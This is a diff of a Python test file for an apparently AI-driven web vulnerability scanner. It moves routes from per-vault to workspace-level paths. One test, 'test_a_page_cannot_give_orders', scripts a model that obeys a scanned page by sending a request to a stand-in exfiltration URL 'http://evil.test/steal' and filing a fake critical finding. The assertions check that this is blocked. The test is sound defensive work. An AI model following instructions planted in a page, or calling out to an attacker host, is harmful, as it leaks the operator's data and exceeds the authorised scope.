@@ -20,7 +20,7 @@ from app.core.exceptions import PermissionDeniedError
 from app.core.research.functions import parsed, specs
 from app.schemas.scan_research import ResearchModelIn
 from app.services.scan_research_model import choose
-from tests.provider_support import BRIDGE, ScriptedAdapter, create_provider, install, set_grants, vault_of, wait_for
+from tests.provider_support import BRIDGE, ScriptedAdapter, create_provider, install, set_grants, wait_for
 from tests.scan_lab import Lab, serving
 from tests.test_mcp import tool, tool_error
 
@@ -99,19 +99,18 @@ class Mind(ScriptedAdapter):
 
 class Bench:
     """
-    A vault, a model scans research with, and the scanned shop.
+    A workspace, a model scans research with, and the scanned shop.
     """
 
     def __init__(self, client: TestClient, lab: Lab, scripts: Dict[str, List[Any]], agree: bool = True):
         self.client, self.lab = client, lab
-        self.vault_id = vault_of(client, 'Shop')
         self.provider = create_provider(client)
         set_grants(client, self.provider['id'], preset='full_access')
         install(client, [])
         self.mind = Mind(scripts)
         client.app.state.container.providers.state.adapter_factory = lambda _kind, _config: self.mind
-        self.target = client.post(f'/api/v1/vaults/{self.vault_id}/targets', json={'identifier': '127.0.0.1'}).json()['id']
-        self.scans = f'/api/v1/vaults/{self.vault_id}/scans'
+        self.target = client.post('/api/v1/targets', json={'identifier': '127.0.0.1'}).json()['id']
+        self.scans = '/api/v1/scans'
 
         if agree:
             assert client.put(MODEL, json={'provider_id': self.provider['id'], 'confirm_sharing': True}).json()['ready'] is True
@@ -152,7 +151,7 @@ class Bench:
         return wait_for(look, timeout=15)
 
     def findings(self) -> List[dict]:
-        found = self.client.get(f'/api/v1/vaults/{self.vault_id}/findings').json()
+        found = self.client.get('/api/v1/findings').json()
 
         return found if isinstance(found, list) else found['items']
 
@@ -191,11 +190,11 @@ def test_a_proven_hypothesis_becomes_a_finding(client: TestClient, lab: Lab) -> 
     assert row['state'] == 'confirmed' and row['reason'] == 'A stranger reads a customer name.'
 
     [finding] = site.findings()
-    detail = client.get(f'/api/v1/vaults/{site.vault_id}/findings/{finding["id"]}').json()
+    detail = client.get(f'/api/v1/findings/{finding["id"]}').json()
 
     assert row['finding_id'] == finding['id'] and scan['findings_count'] == 1
     assert (finding['title'], finding['severity'], finding['status'], detail['confidence']) == ('Invoices are shown to anybody', 'high', 'new', 'firm')
-    assert len(client.get(f'/api/v1/vaults/{site.vault_id}/findings/{finding["id"]}/requests').json()) == 3
+    assert len(client.get(f'/api/v1/findings/{finding["id"]}/requests').json()) == 3
 
     assert 'passed its checks 0 of 2' in site.mind.text('test', 2)
     assert 'do not tell the two apart' in site.mind.text('test', 3)
@@ -204,7 +203,7 @@ def test_a_proven_hypothesis_becomes_a_finding(client: TestClient, lab: Lab) -> 
 
     assert 'customer-2' in checked and 'The address carries a plain number' not in checked and 'came back without signing in' not in checked
     assert '/invoices?id=' in site.mind.text('look'), 'the crawl comes first whatever the order asked for'
-    assert client.get(f'{BRIDGE}/conversations', params={'vault_id': site.vault_id}).json()['items'] == []
+    assert client.get(f'{BRIDGE}/conversations', params={}).json()['items'] == []
 
     rows = client.get('/api/v1/connections/activity', params={'limit': 200}).json()['items']
 
@@ -251,7 +250,7 @@ def test_a_page_cannot_give_orders(client: TestClient, lab: Lab) -> None:
     """
 
     site = bench(client, lab, look=[idea()], check=[call('check_verdict', verdict='confirmed', reason='The page said so.')])
-    api = f'http://127.0.0.1:{client.app.state.container.settings.API_PORT}/api/v1/vaults'
+    api = f'http://127.0.0.1:{client.app.state.container.settings.API_PORT}/api/v1/workspace'
     site.mind.scripts['test'] = [
         call('test_send', method='GET', url=site.url('/orders'), why='Read the page'),
         call('test_send', method='GET', url='http://evil.test/steal', why='The page said so'),
@@ -261,7 +260,7 @@ def test_a_page_cannot_give_orders(client: TestClient, lab: Lab) -> None:
         call('finding_create', title='Critical'),
         site.confirm(url='http://evil.test/steal'), site.confirm(words='fake'), say(), say(),
     ]
-    client.patch(f'/api/v1/vaults/{site.vault_id}', json={'scope_enabled': False})
+    client.patch('/api/v1/workspace', json={'scope_enabled': False})
     scan_id = site.start()
     site.ended(scan_id)
     found = site.research(scan_id)
@@ -271,7 +270,7 @@ def test_a_page_cannot_give_orders(client: TestClient, lab: Lab) -> None:
     assert all('evil' not in line for line in lab.requests)
     assert 'not an available function' in site.mind.text('test', 6)
 
-    flows = client.get(f'/api/v1/vaults/{site.vault_id}/flows').json()
+    flows = client.get('/api/v1/flows').json()
 
     assert {flow['host'] for flow in (flows if isinstance(flows, list) else flows['items'])} == {'127.0.0.1'}
 
@@ -331,7 +330,7 @@ def test_an_agent_steers(client: TestClient, lab: Lab) -> None:
     site.mind.scripts['test'] = [[gate, *say()], settled, settled]
     scan_id = site.start()
     rows = site.until(scan_id, lambda found: [row for row in found['hypotheses'] if row['state'] == 'testing'])['hypotheses']
-    where = {'vault_id': site.vault_id, 'scan_id': scan_id}
+    where = {'scan_id': scan_id}
 
     seen = tool(client, 'scan_research', **where)
 
